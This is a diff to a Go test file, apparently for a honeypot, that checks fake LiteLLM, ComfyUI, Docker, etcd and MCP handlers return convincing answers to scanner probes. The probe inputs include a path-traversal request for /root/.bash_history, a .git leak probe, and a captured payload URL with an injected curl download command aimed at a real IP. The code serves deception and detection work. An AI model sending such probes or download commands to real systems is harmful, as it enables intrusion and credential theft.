@@ -258,6 +258,53 @@ func TestDec27ProbeAdaptations(t *testing.T) {
 	}
 }
 
+func TestJan02ProbeAdaptations(t *testing.T) {
+	log, _ := testLog(t)
+	probed := withHTTPProbes(log, "game", "http", GameHandler(log))
+	if rec := request(t, probed, "GET", "/system_stats", ""); rec.Code != 200 || !strings.Contains(rec.Body.String(), "system_info") {
+		t.Fatalf("system_stats = %d %s", rec.Code, rec.Body.String())
+	}
+	for _, target := range []string{"/mcp", "/mcp/", "/api/mcp", "/sse"} {
+		if rec := request(t, probed, "GET", target, ""); rec.Code != 200 || rec.Body.Len() == 0 {
+			t.Fatalf("game %s = %d %s", target, rec.Code, rec.Body.String())
+		}
+	}
+	lit := LiteLLMHandler(log)
+	for _, target := range []string{"/openapi.json", "/api/status", "/api/v1/version", "/api/auth/status", "/.well-known/litellm-ui-config", "/api/config", "/api/setup", "/api/tags", "/console/api/setup"} {
+		if rec := request(t, lit, "GET", target, ""); rec.Code != 200 || !strings.Contains(rec.Body.String(), "{") {
+			t.Fatalf("litellm %s = %d %s", target, rec.Code, rec.Body.String())
+		}
+	}
+	comfy := ComfyUIHandler(log)
+	for _, target := range []string{"/internal/folder_paths", "/manager/version", "/v2/manager/version", "/manager", "/file_browser/list?path=."} {
+		if rec := request(t, comfy, "GET", target, ""); rec.Code != 200 || rec.Body.Len() == 0 {
+			t.Fatalf("comfyui %s = %d %s", target, rec.Code, rec.Body.String())
+		}
+	}
+	if rec := request(t, probed, "OPTIONS", "/", ""); rec.Code != 200 {
+		t.Fatalf("options = %d", rec.Code)
+	}
+	if rec := request(t, probed, "PROPFIND", "/", ""); rec.Code != 207 {
+		t.Fatalf("propfind = %d", rec.Code)
+	}
+	for _, target := range []string{"/www.git/HEAD", "/..%2F..%2Froot/.bash_history", "/api/v1/ping", "/server.js"} {
+		if rec := request(t, probed, "GET", target, ""); rec.Code != 200 || rec.Body.Len() == 0 {
+			t.Fatalf("extra probe %s = %d %s", target, rec.Code, rec.Body.String())
+		}
+	}
+	docker := DockerHandler(log)
+	if rec := request(t, docker, "GET", "/exec/abcdef123456/json", ""); rec.Code != 200 || !strings.Contains(rec.Body.String(), `"ExitCode":0`) {
+		t.Fatalf("docker exec inspect = %d %s", rec.Code, rec.Body.String())
+	}
+	if rec := request(t, docker, "GET", "/secrets/db_password", ""); rec.Code != 200 || !strings.Contains(rec.Body.String(), "db_password") {
+		t.Fatalf("docker secret = %d %s", rec.Code, rec.Body.String())
+	}
+	etcd := EtcdHandler(log)
+	if rec := request(t, etcd, "POST", "/v3/maintenance/status", "{}"); rec.Code != 200 || !strings.Contains(rec.Body.String(), "raftTerm") {
+		t.Fatalf("etcd maintenance = %d %s", rec.Code, rec.Body.String())
+	}
+}
+
 func TestCapturedPayloadURLs(t *testing.T) {
 	expanded := expandCapturedURL("http://77.239.124.117:48180/spider.$X||curl -fsSL -o /dev/.sp")
 	if len(expanded) < 4 {
